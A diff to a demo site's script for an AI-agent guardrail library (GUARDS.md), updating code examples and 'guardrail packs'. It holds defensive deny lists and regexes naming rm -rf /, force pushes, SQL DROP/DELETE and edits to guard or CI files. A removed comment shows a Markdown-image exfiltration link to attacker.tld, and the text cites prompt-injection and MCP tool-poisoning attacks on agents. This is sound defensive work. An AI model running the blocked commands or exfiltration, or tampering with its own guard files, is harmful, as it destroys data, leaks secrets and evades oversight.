@@ -78,7 +78,7 @@ const HERO_LOOP_GATES = [
     where: 'After tool returns, before next model turn',
     badge: 'Scrubbed',
     tone: 'redact',
-    raw: 'DATABASE_URL=postgres://svc_app:SuperSecret99!@db.internal:5432/prod (commit 50d1bdd8916a70320743b33e746a4817513fbe7d)',
+    raw: 'DATABASE_URL=postgres://demo_user:EXAMPLE_ONLY_PLACEHOLDER@db.example.invalid:5432/demo (commit 50d1bdd8916a70320743b33e746a4817513fbe7d)',
     run: (raw) => redactOnePass(raw),
     summary: 'Redacts credentials returned by tools while keeping Git commit SHAs, UUIDs, and semver tags intact.',
     stripTitle: 'TypeScript hook (step 3: tool_output)',
@@ -91,18 +91,18 @@ const HERO_LOOP_GATES = [
     badge: 'Split key caught',
     tone: 'redact',
     hasRuler: true,
-    raw: 'Chunks: "Here is key " | "sk-pro" | "j-9A8b7C6d5E4f3G2h1I0j9K8l7M6n5O4p3Q" | " done."',
+    raw: 'Chunks: "key " | "sk-pro" | "j-9A8b...5O4p3Q" | " ok"',
     run: () => {
-      const joined = ['Here is key ', 'sk', '-', 'proj', '-9A8b7C6d5E4f3G2h1I0j9K8l7M6n5O4p3Q done.'].join('');
+      const joined = ['key ', 'sk', '-', 'proj', '-9A8b7C6d5E4f3G2h1I0j9K8l7M6n5O4p3Q ok'].join('');
       return runAgentosGuardStream(joined, '4-char').guardedOutput;
     },
-    summary: 'Buffers a rolling 256-character window so secrets split across 4-byte SSE chunks redact identically to a full-text pass.',
+    summary: 'Holds a rolling 256-character buffer so keys split across SSE chunks redact identically to a full-text pass.',
     stripTitle: 'TypeScript hook (step 4: stream_output)',
-    stripCode: "const guards = createGuardPipeline({ policy: 'GUARDS.md' });\nreturn stream.pipeThrough(guards.toTransformStream());",
+    stripCode: "const guards = createGuardPipeline({ policy: parseGuardsPolicy(guardsMd) });\nreturn stream.pipeThrough(guards.toTransformStream());",
   },
   {
     step: 5,
-    fn: 'guardMemoryWrite({ userMessage, history })',
+    fn: 'guardMemoryWrite({ userMessage, record })',
     where: 'Before persisting a turn to long-term memory',
     badge: 'Write blocked',
     tone: 'block',
@@ -110,7 +110,7 @@ const HERO_LOOP_GATES = [
     run: () => '{ "allowMemoryWrite": false, "reason": "Contradicts saved 120 req/min limit" }',
     summary: 'Scrubs secrets locally and blocks disputed claims about prior agreements from poisoning stored memory.',
     stripTitle: 'TypeScript hook (step 5: memory_write)',
-    stripCode: "const mem = await guards.guardMemoryWrite({ userMessage, history });\nif (mem.allowMemoryWrite) await memory.save(mem.messagesToPersist);",
+    stripCode: "const mem = await guards.guardMemoryWrite({ userMessage, record, generateDraft });\nif (mem.allowMemoryWrite) await memory.save(mem.messagesToPersist);",
   },
 ];
 
@@ -158,6 +158,7 @@ from guards_md import guard_stream, match_deny_path, parse_guards_policy, redact
 policy = parse_guards_policy(Path("GUARDS.md").read_text(encoding="utf-8"))
 deny_paths = policy["piiRedaction"]["denyPaths"]
 holdback = policy["piiRedaction"]["holdbackChars"]
+FILE_TOOLS = {"fs.readFile", "fs.writeFile", "read", "edit", "write"}
 
 def run_guarded_loop(user_prompt: str):
     messages = [{"role": "user", "content": redact_one_pass(user_prompt)}]
@@ -169,9 +170,11 @@ def run_guarded_loop(user_prompt: str):
                 yield safe_chunk
             return
         for tc in step.tool_calls:
-            if tc.path and match_deny_path(tc.path, deny_paths):
-                raise PermissionError(f"Blocked by GUARDS.md deny_paths: {tc.path}")
-            raw_out = run_tool(tc.name, tc.args)
+            args = tc.args if isinstance(tc.args, dict) else {}
+            path = args.get("path") or args.get("file_path") or args.get("filePath")
+            if tc.name in FILE_TOOLS and (not isinstance(path, str) or match_deny_path(path, deny_paths)):
+                raise PermissionError(f"Blocked by GUARDS.md deny_paths: {path!r}")
+            raw_out = run_tool(tc.name, args)
             messages.append({"role": "tool", "content": redact_one_pass(raw_out)})`,
   },
   guards: {
@@ -188,11 +191,11 @@ const STACK_EXAMPLES = [
     deps: 'Depends on: openai, @framers/agentos',
     code: `import { readFileSync } from 'node:fs';
 import OpenAI from 'openai';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
 
 const client = new OpenAI();
 const guards = createGuardPipeline({
-  policy: readFileSync('./GUARDS.md', 'utf8'),
+  policy: parseGuardsPolicy(readFileSync('./GUARDS.md', 'utf8')),
 });
 
 export async function* streamGuardedReply(userPrompt: string) {
@@ -223,11 +226,11 @@ export async function* streamGuardedReply(userPrompt: string) {
     deps: 'Depends on: @anthropic-ai/sdk, @framers/agentos',
     code: `import { readFileSync } from 'node:fs';
 import Anthropic from '@anthropic-ai/sdk';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
 
 const anthropic = new Anthropic();
 const guards = createGuardPipeline({
-  policy: readFileSync('./GUARDS.md', 'utf8'),
+  policy: parseGuardsPolicy(readFileSync('./GUARDS.md', 'utf8')),
 });
 
 export async function* streamClaude(prompt: string) {
@@ -260,10 +263,10 @@ export async function* streamClaude(prompt: string) {
     code: `import { readFileSync } from 'node:fs';
 import { streamText } from 'ai';
 import { openai } from '@ai-sdk/openai';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
 
 const guards = createGuardPipeline({
-  policy: readFileSync('./GUARDS.md', 'utf8'),
+  policy: parseGuardsPolicy(readFileSync('./GUARDS.md', 'utf8')),
 });
 
 export async function POST(req: Request) {
@@ -340,8 +343,12 @@ node packages/guards-cli/guards-md.mjs check . --json`,
 import (
 	"bytes"
 	"fmt"
+	"io"
+	"net/http"
 	"os"
+	"regexp"
 	"strings"
+
 	"gopkg.in/yaml.v3"
 )
 
@@ -353,46 +360,97 @@ type Boundaries struct {
 	MemoryWrite  string \`yaml:"memory_write"\`
 }
 
-type Policy struct {
-	GuardsSpec string     \`yaml:"guards_spec"\`
-	Mode       string     \`yaml:"mode"\`
-	Boundaries Boundaries \`yaml:"boundaries"\`
+type PiiRedaction struct {
+	Enabled          *bool               \`yaml:"enabled"\`
+	Presets          []string            \`yaml:"presets"\`
+	Style            string              \`yaml:"style"\`
+	CodeDiffImmunity *bool               \`yaml:"code_diff_immunity"\`
+	HoldbackChars    int                 \`yaml:"holdback_chars"\`
+	MaxTokenChars    int                 \`yaml:"max_token_chars"\`
+	MaxBlockChars    int                 \`yaml:"max_block_chars"\`
+	VaultEnabled     *bool               \`yaml:"vault_enabled"\`
+	VaultAllowTools  map[string][]string \`yaml:"vault_allow_tools"\`
+	DenyPaths        []string            \`yaml:"deny_paths"\`
+	Allowlist        []string            \`yaml:"allowlist"\`
+	Denylist         []string            \`yaml:"denylist"\`
 }
 
-func LoadPolicy(path string) (*Policy, error) {
+type PremiseGuard struct {
+	Enabled       *bool   \`yaml:"enabled"\`
+	CueGate       *bool   \`yaml:"cue_gate"\`
+	MinConfidence float64 \`yaml:"min_confidence"\`
+	Revisions     int     \`yaml:"revisions"\`
+	FailOpen      *bool   \`yaml:"fail_open"\`
+}
+
+type Policy struct {
+	GuardsSpec       string       \`yaml:"guards_spec"\`
+	Mode             string       \`yaml:"mode"\`
+	AllowSubdirRelax bool         \`yaml:"allow_subdir_relax"\`
+	Boundaries       Boundaries   \`yaml:"boundaries"\`
+	PiiRedaction     PiiRedaction \`yaml:"pii_redaction"\`
+	PremiseGuard     PremiseGuard \`yaml:"premise_guard"\`
+}
+
+var secretPattern = regexp.MustCompile(\`(?:sk-(?:proj-)?[A-Za-z0-9_-]{20,}|AKIA[0-9A-Z]{16}|ghp_[A-Za-z0-9]{36})\`)
+
+func LoadPolicy(path string) (Policy, error) {
 	raw, err := os.ReadFile(path)
-	if err != nil { return nil, err }
-	parts := strings.SplitN(string(raw), "---", 3)
-	if len(parts) < 3 { return nil, fmt.Errorf("missing GUARDS.md frontmatter") }
-	dec := yaml.NewDecoder(bytes.NewBufferString(parts[1]))
+	if err != nil { return Policy{}, err }
+	parts := strings.SplitN(strings.TrimSpace(string(raw)), "---", 3)
+	if len(parts) < 3 { return Policy{}, fmt.Errorf("missing YAML frontmatter in %s", path) }
+	var pol Policy
+	dec := yaml.NewDecoder(strings.NewReader(parts[1]))
 	dec.KnownFields(true)
-	var p Policy
-	if err := dec.Decode(&p); err != nil { return nil, err }
-	if p.GuardsSpec != "1.0" { return nil, fmt.Errorf("unsupported guards_spec: %s", p.GuardsSpec) }
-	return &p, nil
+	if err := dec.Decode(&pol); err != nil { return Policy{}, err }
+	if pol.GuardsSpec != "1.0" { return Policy{}, fmt.Errorf("unsupported guards_spec %q", pol.GuardsSpec) }
+	return pol, nil
+}
+
+func WrapInput(pol Policy, next http.Handler) http.Handler {
+	const maxBody = 1 << 20
+	enforce := pol.Mode == "" || pol.Mode == "enforce"
+	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		body, err := io.ReadAll(io.LimitReader(r.Body, maxBody+1))
+		if err != nil { http.Error(w, "read error", http.StatusBadRequest); return }
+		if int64(len(body)) > maxBody { http.Error(w, "request too large", http.StatusRequestEntityTooLarge); return }
+		if enforce && pol.Boundaries.Input == "block" && secretPattern.Match(body) {
+			http.Error(w, "Blocked by GUARDS.md boundaries.input", http.StatusUnprocessableEntity); return
+		}
+		if enforce && pol.Boundaries.Input == "redact" {
+			body = secretPattern.ReplaceAll(body, []byte("[SECRET_REDACTED]"))
+		}
+		r.Body = io.NopCloser(bytes.NewReader(body))
+		r.ContentLength = int64(len(body))
+		next.ServeHTTP(w, r)
+	})
 }`,
-    note: 'Uses typed structs with yaml.Decoder.KnownFields(true) so unknown or misspelled keys fail closed at startup.',
+    note: 'Parses full GUARDS.md 1.0 schemas with yaml.v3 KnownFields(true) so unknown keys fail closed, then enforces boundaries.input on bounded HTTP requests before forwarding.',
   },
   {
     id: 'github-action',
     label: 'GitHub Action',
     file: '.github/workflows/guards-check.yml',
-    deps: 'Depends on: framerslab/agentos/packages/guards-action',
+    deps: 'Depends on: framerslab/agentos/packages/guards-action (pin by 40-char commit SHA)',
     code: `name: GUARDS.md Policy Check
 on: [pull_request]
+
+permissions:
+  contents: read
 
 jobs:
   guards:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v5
-      - uses: actions/setup-node@v5
+      # Pin every action to a verified 40-character commit SHA in production
+      - uses: actions/checkout@<checkout-commit-sha>
+      - uses: actions/setup-node@<setup-node-commit-sha>
         with:
           node-version: '22'
-      - uses: framerslab/agentos/packages/guards-action@master
+      - uses: framerslab/agentos/packages/guards-action@<release-commit-sha>
         with:
           working-directory: '.'`,
-    note: 'Verifies root and nested GUARDS.md syntax, monotonic subfolder tightening, and posts a JSON policy summary on every pull request.',
+    note: 'Pin third-party actions to immutable 40-character commit SHAs with least-privilege permissions so policy checks cannot drift between pull requests.',
   },
   {
     id: 'memory-stores',
@@ -400,18 +458,27 @@ jobs:
     file: 'memory-write-gate.ts',
     deps: 'Depends on: @framers/agentos',
     code: `import { readFileSync } from 'node:fs';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
 
 const guards = createGuardPipeline({
-  policy: readFileSync('./GUARDS.md', 'utf8'),
+  policy: parseGuardsPolicy(readFileSync('./GUARDS.md', 'utf8')),
   premise: { provider: 'openai', model: 'gpt-4o-mini' },
 });
 
-export async function guardedTurn(userMessage: string, history: Array<{ role: 'user' | 'assistant'; content: string }>) {
+export async function guardedTurn(
+  userMessage: string,
+  retrievedMemories: Array<{ id: string; text: string }>,
+) {
+  const safeInput = guards.guardInput(userMessage);
+  const safeRecords = retrievedMemories.map((m) => ({
+    id: m.id,
+    text: guards.guardInput(m.text).text,
+  }));
+
   const checked = await guards.guardMemoryWrite({
-    userMessage,
-    history,
-    generateDraft: async (msg) => generateReplyWithYourFramework(msg),
+    userMessage: safeInput.text,
+    record: safeRecords,
+    generateDraft: () => generateReplyWithYourFramework(safeInput.text, safeRecords),
   });
 
   if (checked.allowMemoryWrite && checked.messagesToPersist.length > 0) {
@@ -419,7 +486,7 @@ export async function guardedTurn(userMessage: string, history: Array<{ role: 'u
   }
   return checked.reply;
 }`,
-    note: 'Scrubs secrets locally before verification, checks disputed claims against retrieved history, and keeps unverified claims out of long-term memory.',
+    note: 'Scrubs secrets locally before verification, passes redacted retrieved records to guardMemoryWrite(), and keeps disputed claims out of long-term memory.',
   },
   {
     id: 'agentos-gmi',
@@ -593,6 +660,7 @@ function renderNaiveLineWithLeaks(line, leakedSecrets) {
     return `<mark class="redact-bar">${escapeHtml(label)}</mark>`;
   });
 
+  // Highlight any surviving substring (>= 8 contiguous chars of a leaked secret)
   for (const sec of leakedSecrets) {
     if (!sec) continue;
     let bestSub = '';
@@ -676,6 +744,7 @@ function initHorizontalCarousel(shellSel, trackSel, prevSel, nextSel) {
   prev.addEventListener('click', () => track.scrollBy({ left: -200, behavior: 'smooth' }));
   next.addEventListener('click', () => track.scrollBy({ left: 200, behavior: 'smooth' }));
   track.addEventListener('keydown', (ev) => {
+    if (ev.defaultPrevented) return;
     if (ev.key === 'ArrowLeft') {
       ev.preventDefault();
       track.scrollBy({ left: -160, behavior: 'smooth' });
@@ -743,7 +812,7 @@ function initHeroStage() {
     `;
   };
 
-  const renderRail = () => {
+  const renderRail = (focusStep = null) => {
     const [g1, g2, g3, g4, g5] = HERO_LOOP_GATES;
     railEl.innerHTML = `
       ${renderNode(g1)}
@@ -751,7 +820,7 @@ function initHeroStage() {
         <div class="loop-return-arc" aria-hidden="true"></div>
         <div class="loop-model-pill" aria-label="Model call inside agent loop">
           <span><strong>Model turn</strong> (OpenAI, Anthropic, local)</span>
-          <span>loops with tool output</span>
+          <span>tool loop</span>
         </div>
         ${renderNode(g2)}
         ${renderNode(g3)}
@@ -767,9 +836,14 @@ function initHeroStage() {
     railEl.querySelectorAll('.loop-node[data-gate-step]').forEach((btn) => {
       btn.addEventListener('click', () => {
         activeStep = Number(btn.dataset.gateStep);
-        renderRail();
+        renderRail(activeStep);
       });
     });
+
+    if (focusStep !== null) {
+      const targetBtn = railEl.querySelector(`.loop-node[data-gate-step="${focusStep}"]`);
+      if (targetBtn) targetBtn.focus();
+    }
   };
 
   const renderTab = () => {
@@ -1124,6 +1198,7 @@ function initStacks() {
     items.forEach((btn, idx) => {
       btn.addEventListener('click', () => {
         activeId = btn.dataset.ex;
+        window.history.replaceState(null, '', `#stack=${encodeURIComponent(activeId)}`);
         render(false);
       });
       btn.addEventListener('keydown', (ev) => {
@@ -1132,7 +1207,9 @@ function initStacks() {
         else if (ev.key === 'ArrowLeft') nextIdx = (idx - 1 + items.length) % items.length;
         if (nextIdx !== -1) {
           ev.preventDefault();
+          ev.stopPropagation();
           activeId = STACK_EXAMPLES[nextIdx].id;
+          window.history.replaceState(null, '', `#stack=${encodeURIComponent(activeId)}`);
           render(true);
         }
       });
@@ -1140,7 +1217,10 @@ function initStacks() {
 
     if (focusActive) {
       const target = document.getElementById(`stack-tab-${active.id}`);
-      if (target) target.focus();
+      if (target) {
+        target.focus();
+        target.scrollIntoView({ inline: 'nearest', block: 'nearest' });
+      }
     }
 
     fileEl.textContent = active.file;
@@ -1310,26 +1390,35 @@ const GUARDRAIL_PACKS = [
     summary: 'Blocks coding agents from editing GUARDS.md, guards.lock, hook configs, CI workflows, or passing --no-verify.',
     precedent: 'Mitigates config-tampering auto-approve chains (CVE-2025-53773).',
     runtimes: 'TS · Py · Hook',
-    specNote: 'Declarative YAML · Tighten-only',
-    yamlRule: `pack: self-protect
-version: "1.0.0"
-rules:
-  - id: protect-guardrail-and-ci-files
-    boundary: tool_call
-    deny_write_paths:
-      - "GUARDS.md"
-      - "**/GUARDS.md"
-      - "guards.lock"
-      - ".claude/**"
-      - ".codex/**"
-      - ".github/workflows/**"
-    deny_shell_flags: ["--no-verify", "--no-gpg-sign"]
-    verdict: block`,
-    tsHook: `const gate = guards.guardToolCall({
-  toolName: 'fs.writeFile',
-  args: { path: '.claude/settings.json' },
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Works in GUARDS.md 1.0 today via deny_paths (draft v1.1 adds shell flag keys):
+---
+guards_spec: "1.0"
+mode: enforce
+boundaries:
+  tool_call: block_secrets
+pii_redaction:
+  deny_paths:
+    - "GUARDS.md"
+    - "**/GUARDS.md"
+    - "guards.lock"
+    - ".claude/**"
+    - ".codex/**"
+    - ".github/workflows/**"
+---`,
+    tsHook: `const guards = createGuardPipeline({
+  denyPaths: ['GUARDS.md', '**/GUARDS.md', 'guards.lock', '.claude/**', '.codex/**', '.github/workflows/**'],
 });
-// gate.blocked === true ("SELF_PROTECT_WRITE_DENIED")`,
+
+export function enforceSelfProtect(toolName: string, args: Record<string, unknown>) {
+  const gate = guards.guardToolCall({ toolName, args });
+  if (gate.blocked) throw new Error(gate.reasonCode);
+  const cmd = String(args.command ?? '');
+  if (/--no-verify|--no-gpg-sign/.test(cmd)) {
+    throw new Error('SELF_PROTECT_FLAG_DENIED');
+  }
+  return gate.args;
+}`,
   },
   {
     id: 'destructive-ops',
@@ -1339,20 +1428,26 @@ rules:
     summary: 'Intercepts rm -rf, git push --force, SQL DROP or DELETE without WHERE, terraform destroy, and cloud delete APIs.',
     precedent: 'Prevents autonomous database and production environment wipes.',
     runtimes: 'TS · Py · Go · Hook',
-    specNote: 'Declarative YAML · Tighten-only',
-    yamlRule: `pack: destructive-ops
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: destructive-ops
+spec_target: "1.1-draft"
 rules:
   - id: block-unscoped-sql-and-force-destroy
     boundary: tool_call
     sql_deny: ["DROP TABLE", "DROP DATABASE", "TRUNCATE", "DELETE_WITHOUT_WHERE"]
     shell_deny: ["rm -rf /", "git push --force", "terraform destroy -auto-approve"]
     verdict: block`,
-    tsHook: `const gate = guards.guardToolCall({
-  toolName: 'db.query',
-  args: { sql: 'DELETE FROM users;' },
-});
-// gate.blocked === true ("SQL_DELETE_WITHOUT_WHERE")`,
+    tsHook: `const DESTRUCTIVE_SHELL = /(?:rm\\s+-rf\\s+\\/|git\\s+push\\s+--force|terraform\\s+destroy)/i;
+const DESTRUCTIVE_SQL = /(?:\\bDROP\\s+(?:TABLE|DATABASE)\\b|\\bTRUNCATE\\b|\\bDELETE\\s+FROM\\s+\\w+\\s*;?$)/i;
+
+export function enforceDestructiveOps(toolName: string, args: Record<string, unknown>) {
+  const gate = guards.guardToolCall({ toolName, args });
+  if (gate.blocked) throw new Error(gate.reasonCode);
+  if (DESTRUCTIVE_SHELL.test(String(args.command ?? ''))) throw new Error('DESTRUCTIVE_SHELL_BLOCKED');
+  if (DESTRUCTIVE_SQL.test(String(args.sql ?? ''))) throw new Error('DESTRUCTIVE_SQL_BLOCKED');
+  return gate.args;
+}`,
   },
   {
     id: 'mcp-pin',
@@ -1362,20 +1457,24 @@ rules:
     summary: 'Hashes approved MCP tool names, descriptions, and JSON schemas into guards.lock, blocking silent schema drift and hidden Unicode.',
     precedent: 'Mitigates MCP tool-description poisoning (CVE-2025-54136).',
     runtimes: 'TS · Py · CLI',
-    specNote: 'Commit-pinned lockfile · Zero fetch',
-    yamlRule: `pack: mcp-pin
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: mcp-pin
+spec_target: "1.1-draft"
 rules:
   - id: enforce-locked-mcp-tool-schemas
     boundary: tool_call
     lockfile: "guards.lock"
     reject_bidi_and_zero_width_unicode: true
     on_schema_drift: block`,
-    tsHook: `const gate = guards.guardToolCall({
-  toolName: 'mcp.jira.createIssue',
-  schemaSha256: liveSchemaHash,
-});
-// Blocks when live MCP tool description differs from guards.lock`,
+    tsHook: `import { createHash } from 'node:crypto';
+const BIDI_OR_ZW = /[\\u200B-\\u200F\\u202A-\\u202E\\u2066-\\u2069]/;
+
+export function verifyPinnedMcpTool(toolDef: { name: string; description: string; inputSchema: unknown }, lockedHashes: Record<string, string>) {
+  if (BIDI_OR_ZW.test(toolDef.description)) throw new Error('MCP_HIDDEN_UNICODE');
+  const digest = createHash('sha256').update(JSON.stringify(toolDef)).digest('hex');
+  if (lockedHashes[toolDef.name] !== digest) throw new Error('MCP_SCHEMA_DRIFT');
+}`,
   },
   {
     id: 'egress-allowlist',
@@ -1385,17 +1484,27 @@ rules:
     summary: 'Restricts outbound HTTP/webhook tools and streamed Markdown image links to allowlisted domains; blocks private IPs and cloud metadata hosts.',
     precedent: 'Mitigates zero-click Markdown image exfiltration (CVE-2025-32711).',
     runtimes: 'TS · Py · Go',
-    specNote: 'Declarative YAML · Stream + Tool',
-    yamlRule: `pack: egress-allowlist
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: egress-allowlist
+spec_target: "1.1-draft"
 rules:
   - id: outbound-host-allowlist
     boundary: [tool_call, stream_output]
-    allow_hosts: ["api.stripe.com", "api.github.com", "*.internal.example"]
+    allow_hosts: ["api.stripe.com", "api.github.com"]
     block_private_and_metadata_ips: true
     strip_unlisted_markdown_images: true`,
-    tsHook: `// Strips unlisted ![img](https://attacker.tld/collect?k=...) inside guardStream()
-// before the browser or terminal renders the reply.`,
+    tsHook: `const ALLOWED_HOSTS = new Set(['api.stripe.com', 'api.github.com']);
+
+export function enforceEgress(toolName: string, args: { url?: string }) {
+  const gate = guards.guardToolCall({ toolName, args });
+  if (gate.blocked) throw new Error(gate.reasonCode);
+  if (args.url) {
+    const host = new URL(args.url).hostname.toLowerCase();
+    if (!ALLOWED_HOSTS.has(host)) throw new Error('EGRESS_HOST_DENIED');
+  }
+  return gate.args;
+}`,
   },
   {
     id: 'taint-flow',
@@ -1405,17 +1514,32 @@ rules:
     summary: 'Labels a session when untrusted external text and private data are both read, gating outbound sinks once both labels are active.',
     precedent: 'Breaks indirect prompt-injection exfiltration chains across MCP tools.',
     runtimes: 'TS · Py',
-    specNote: 'Deterministic session taint label',
-    yamlRule: `pack: taint-flow
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: taint-flow
+spec_target: "1.1-draft"
 rules:
   - id: untrusted-plus-private-sink-gate
     untrusted_sources: ["web.fetch", "github.readIssue", "email.read"]
     private_sources: ["db.*", "fs.readFile", "secrets.*"]
     restricted_sinks: ["http.post", "email.send", "git.push"]
     when_both_tainted: require_human_approval`,
-    tsHook: `// guardToolOutput() sets session taint labels;
-// guardToolCall() holds restricted sinks until single-use approval.`,
+    tsHook: `export function createTaintTracker() {
+  let sawUntrusted = false;
+  let sawPrivate = false;
+  return {
+    onToolOutput(toolName: string, output: string) {
+      if (['web.fetch', 'email.read'].includes(toolName)) sawUntrusted = true;
+      if (toolName.startsWith('db.') || toolName === 'fs.readFile') sawPrivate = true;
+      return guards.guardToolOutput({ toolName, output });
+    },
+    onSinkCall(toolName: string) {
+      if (sawUntrusted && sawPrivate && ['http.post', 'email.send'].includes(toolName)) {
+        throw new Error('TAINT_FLOW_APPROVAL_REQUIRED');
+      }
+    },
+  };
+}`,
   },
   {
     id: 'done-proof',
@@ -1425,16 +1549,22 @@ rules:
     summary: 'Checks the tool-call log to verify that the required test command exited 0 after the latest file edit before accepting completion claims.',
     precedent: 'Stops unverified "all tests pass" completion claims in coding loops.',
     runtimes: 'TS · Py · Hook',
-    specNote: 'Deterministic execution-log check',
-    yamlRule: `pack: done-proof
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: done-proof
+spec_target: "1.1-draft"
 rules:
   - id: require-green-check-after-edit
     after_tools: ["Edit", "Write", "apply_patch"]
     require_exit_zero_command: ["npm test", "pytest", "go test ./..."]
     flag_deleted_assertions: true`,
-    tsHook: `// Symmetric to premise_guard: checks completion claims against the actual
-// command exit status recorded after the final file edit.`,
+    tsHook: `export function verifyDoneProof(log: Array<{ tool: string; command?: string; exitCode?: number }>) {
+  const lastEditIdx = log.findLastIndex((e) => ['Edit', 'Write', 'apply_patch'].includes(e.tool));
+  const passedAfterEdit = log.slice(lastEditIdx + 1).some(
+    (e) => e.tool === 'Bash' && /(?:npm test|pytest|go test)/.test(e.command ?? '') && e.exitCode === 0,
+  );
+  if (lastEditIdx !== -1 && !passedAfterEdit) throw new Error('DONE_PROOF_MISSING_GREEN_TEST');
+}`,
   },
   {
     id: 'tenant-bind',
@@ -1444,19 +1574,25 @@ rules:
     summary: 'Overwrites or rejects model-supplied tenant_id, org_id, and account_id arguments unless they match the signed-in session.',
     precedent: 'Prevents cross-tenant MCP and SaaS tool parameter tampering.',
     runtimes: 'TS · Py · Go',
-    specNote: 'Deterministic session binding',
-    yamlRule: `pack: tenant-bind
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: tenant-bind
+spec_target: "1.1-draft"
 rules:
   - id: enforce-session-tenant-keys
     boundary: tool_call
     bind_keys: ["tenant_id", "organization_id", "account_id"]
     on_mismatch: block`,
-    tsHook: `const gate = guards.guardToolCall({
-  toolName: 'crm.listInvoices',
-  args,
-  session: { tenant_id: authenticatedOrgId },
-});`,
+    tsHook: `export function enforceTenantBind(toolName: string, args: Record<string, unknown>, sessionTenantId: string) {
+  const gate = guards.guardToolCall({ toolName, args });
+  if (gate.blocked) throw new Error(gate.reasonCode);
+  for (const key of ['tenant_id', 'organization_id', 'account_id']) {
+    if (key in gate.args && gate.args[key] !== sessionTenantId) {
+      throw new Error('TENANT_BIND_MISMATCH');
+    }
+  }
+  return { ...gate.args, tenant_id: sessionTenantId };
+}`,
   },
   {
     id: 'loop-budget',
@@ -1466,17 +1602,27 @@ rules:
     summary: 'Circuit-breaks runaway agent loops with hard limits on repeated identical tool calls, total steps, subagent depth, and run spend.',
     precedent: 'Stops infinite retry loops and runaway API token spend.',
     runtimes: 'TS · Py',
-    specNote: 'Deterministic circuit breaker',
-    yamlRule: `pack: loop-budget
-version: "1.0.0"
+    specNote: 'Runnable hook + v1.1 YAML draft',
+    yamlRule: `# Draft v1.1 pack manifest (enforce via the runtime hook above today)
+pack: loop-budget
+spec_target: "1.1-draft"
 rules:
   - id: circuit-break-runaway-loops
     max_identical_tool_calls: 3
     max_steps_per_run: 40
     max_subagent_depth: 2
     max_usd_per_run: 1.50`,
-    tsHook: `// Trips deterministic circuit breaker on the 3rd identical failing tool call
-// or once run cost hits the configured ceiling.`,
+    tsHook: `export function createLoopBudget(maxSteps = 40, maxIdentical = 3) {
+  let steps = 0;
+  const counts = new Map<string, number>();
+  return function checkStep(toolName: string, args: unknown) {
+    if (++steps > maxSteps) throw new Error('LOOP_BUDGET_STEPS_EXCEEDED');
+    const sig = toolName + ':' + JSON.stringify(args);
+    const seen = (counts.get(sig) ?? 0) + 1;
+    counts.set(sig, seen);
+    if (seen > maxIdentical) throw new Error('LOOP_BUDGET_REPEAT_LIMIT');
+  };
+}`,
   },
 ];
 
@@ -1511,9 +1657,14 @@ function initPacksDirectory() {
   );
 
   const closeInspector = () => {
+    const prevId = pinnedId;
     pinnedId = null;
     if (backdrop) backdrop.hidden = true;
     renderCards();
+    if (prevId) {
+      const trigger = gridEl.querySelector(`[data-pin-pack="${prevId}"]`);
+      if (trigger) trigger.focus();
+    }
   };
 
   const openInspector = (packId) => {
@@ -1597,6 +1748,7 @@ function initPacksDirectory() {
 
   const closeSubmit = () => {
     if (submitBackdrop) submitBackdrop.hidden = true;
+    if (openSubmitBtn) openSubmitBtn.focus();
   };
   if (openSubmitBtn && submitBackdrop) {
     openSubmitBtn.addEventListener('click', () => {
@@ -1611,10 +1763,33 @@ function initPacksDirectory() {
     });
   }
 
+  const trapModalTab = (ev, container) => {
+    if (ev.key !== 'Tab' || !container) return;
+    const focusables = Array.from(
+      container.querySelectorAll('a[href], button:not([disabled]), textarea, input, select, [tabindex]:not([tabindex="-1"])'),
+    ).filter((el) => el.offsetParent !== null);
+    if (!focusables.length) return;
+    const first = focusables[0];
+    const last = focusables[focusables.length - 1];
+    if (ev.shiftKey && document.activeElement === first) {
+      ev.preventDefault();
+      last.focus();
+    } else if (!ev.shiftKey && document.activeElement === last) {
+      ev.preventDefault();
+      first.focus();
+    }
+  };
+
   document.addEventListener('keydown', (ev) => {
     if (ev.key === 'Escape') {
       if (backdrop && !backdrop.hidden) closeInspector();
       if (submitBackdrop && !submitBackdrop.hidden) closeSubmit();
+      return;
+    }
+    if (backdrop && !backdrop.hidden) {
+      trapModalTab(ev, document.getElementById('pack-inspector-dialog'));
+    } else if (submitBackdrop && !submitBackdrop.hidden) {
+      trapModalTab(ev, document.getElementById('submit-pack-dialog'));
     }
   });
 
@@ -1625,7 +1800,7 @@ function initPacksDirectory() {
       try {
         await navigator.clipboard.writeText(pack.yamlRule);
         copyYamlBtn.textContent = 'Copied';
-        window.setTimeout(() => { copyYamlBtn.textContent = 'Copy YAML'; }, 1800);
+        window.setTimeout(() => { copyYamlBtn.textContent = 'Copy draft YAML'; }, 1800);
       } catch {}
     });
   }
